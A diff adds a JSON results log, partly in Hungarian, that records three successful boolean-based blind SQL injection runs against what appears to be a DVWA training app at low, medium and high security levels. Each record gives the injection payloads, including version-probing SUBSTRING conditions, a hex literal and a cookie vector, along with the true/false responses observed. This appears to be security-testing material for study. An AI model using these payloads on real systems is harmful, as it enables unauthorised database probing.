@@ -1,0 +1,53 @@
+[
+ {
+  "run": 1,
+  "group": "kiegészítő",
+  "level": "low",
+  "module": "SQL Injection (Blind)",
+  "technique": "Boolean-alapú vak SQLi (GET)",
+  "payload": "1' AND 1=1# | 1' AND 1=2# | 1' AND SUBSTRING(VERSION(),1,2)='11'#",
+  "success": true,
+  "observed": "1' AND 1=1# -> exists; 1' AND 1=2# -> MISSING; 1' AND SUBSTRING(VERSION(),1,2)='11'# -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva",
+  "seconds": 2.7,
+  "http_requests": 8,
+  "control_payload": null,
+  "control_blocked": null,
+  "control_observed": null,
+  "screenshot": "screenshots/low-SQL_Injection_Blind.png",
+  "utc": "2026-11-27T13:48:48Z"
+ },
+ {
+  "run": 1,
+  "group": "kiegészítő",
+  "level": "medium",
+  "module": "SQL Injection (Blind)",
+  "technique": "Boolean vak SQLi, numerikus, hex literál (POST lista)",
+  "payload": "1 AND 1=1 | 1 AND 1=2 | 1 AND SUBSTRING(VERSION(),1,2)=0x3131",
+  "success": true,
+  "observed": "1 AND 1=1 -> exists; 1 AND 1=2 -> MISSING; 1 AND SUBSTRING(VERSION(),1,2)=0x3131 -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva",
+  "seconds": 2.7,
+  "http_requests": 6,
+  "control_payload": null,
+  "control_blocked": null,
+  "control_observed": null,
+  "screenshot": "screenshots/medium-SQL_Injection_Blind.png",
+  "utc": "2026-11-27T13:48:57Z"
+ },
+ {
+  "run": 1,
+  "group": "kiegészítő",
+  "level": "high",
+  "module": "SQL Injection (Blind)",
+  "technique": "Boolean vak SQLi a cookie-input.php által beállított 'id' sütiben",
+  "payload": "1' AND 1=1# | 1' AND 1=2# | 1' AND SUBSTRING(VERSION(),1,2)='11'#",
+  "success": true,
+  "observed": "1' AND 1=1# -> exists; 1' AND 1=2# -> MISSING; 1' AND SUBSTRING(VERSION(),1,2)='11'# -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva",
+  "seconds": 3.0,
+  "http_requests": 10,
+  "control_payload": null,
+  "control_blocked": null,
+  "control_observed": null,
+  "screenshot": "screenshots/high-SQL_Injection_Blind.png",
+  "utc": "2026-11-27T13:49:07Z"
+ }
+]
